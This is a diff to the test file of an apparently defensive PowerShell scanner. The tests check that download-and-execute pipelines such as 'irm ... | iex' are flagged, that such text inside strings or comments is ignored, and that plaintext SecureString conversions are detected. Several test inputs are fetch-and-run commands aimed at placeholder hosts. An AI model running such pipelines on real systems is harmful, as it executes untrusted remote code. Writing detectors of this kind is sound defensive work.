@@ -75,8 +75,18 @@ describe("PowerShell", () => {
         "Invoke-RestMethod https://x.invalid/a | Select-Object -ExpandProperty items",
         'Write-Host "do not run: iwr x | iex-like things"',
         "$index = irm https://x.invalid/index.json",
+        // In a string, and behind a trailing comment: not commands.
+        'Write-Host "run: iwr https://x.invalid/a | iex"',
+        "Write-Host hi # then iwr https://x.invalid/a | iex",
       ]),
     ).toEqual([]);
+    // Further pipeline stages, and a variable in front.
+    expect(
+      hits([
+        "irm https://x.invalid/a.ps1 | Out-String | iex",
+        "$r = iwr https://x.invalid/a.ps1 -UseBasicParsing | Select-Object -ExpandProperty Content | Invoke-Expression",
+      ]),
+    ).toEqual(["1:download-execute", "2:download-execute"]);
   });
 
   it("makes a runtime value in Invoke-Expression a hotspot, not a literal", () => {
@@ -133,8 +143,10 @@ describe("PowerShell", () => {
         `$p = ConvertTo-SecureString -String '${secret}' -AsPlainText -Force`,
         `$p = ConvertTo-SecureString -AsPlainText -Force -String "${secret}"`,
         `$p = ConvertTo-SecureString -AsPlainText '${secret}' -Force`,
+        `$p = "${secret}" | ConvertTo-SecureString -AsPlainText -Force`,
+        `'${secret}' | ConvertTo-SecureString -AsPlainText -Force`,
       ]),
-    ).toEqual([1, 2, 3, 4].map((line) => `${line}:plaintext-securestring`));
+    ).toEqual([1, 2, 3, 4, 5, 6].map((line) => `${line}:plaintext-securestring`));
     expect(
       hits([
         "$p = ConvertTo-SecureString $env:PW -AsPlainText -Force",
@@ -171,6 +183,8 @@ describe("PowerShell", () => {
         "[Net.ServicePointManager]::ServerCertificateValidationCallback = { param($s, $c, $ch, $e) $e -eq 'None' }",
         "Invoke-WebRequest $u -SkipCertificateCheck:$false",
         "# -SkipCertificateCheck",
+        'Write-Host "use -SkipCertificateCheck only for testing"',
+        "Write-Host done # irm $u -SkipCertificateCheck",
         "[Net.ServicePointManager]::SecurityProtocol = 'Tls12'",
       ]),
     ).toEqual([]);
